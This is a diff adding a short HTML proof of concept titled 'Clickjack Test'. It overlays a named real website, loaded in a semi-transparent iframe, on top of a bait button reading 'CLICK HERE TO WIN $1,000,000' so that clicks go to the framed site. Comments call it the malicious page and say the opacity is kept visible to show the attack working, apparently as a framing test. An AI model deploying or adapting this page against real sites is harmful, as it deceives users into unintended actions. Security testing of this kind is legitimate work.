@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Clickjack Test</title>
+    <style>
+        /* This is the 'Malicious' site CSS */
+        .fake-button {
+            position: absolute;
+            top: 50px;
+            left: 50px;
+            padding: 20px;
+            background: red;
+            color: white;
+            z-index: 1;
+        }
+
+        /* This is your 'Target' site (Invisible) */
+        iframe {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 1000px;
+            opacity: 0.3; /* Make it semi-visible so you can see the 'hack' work */
+            z-index: 2;
+        }
+    </style>
+</head>
+<body>
+    <div class="fake-button">CLICK HERE TO WIN $1,000,000</div>
+    
+    <iframe src="https://aksaarms.com"></iframe>
+</body>
+</html>
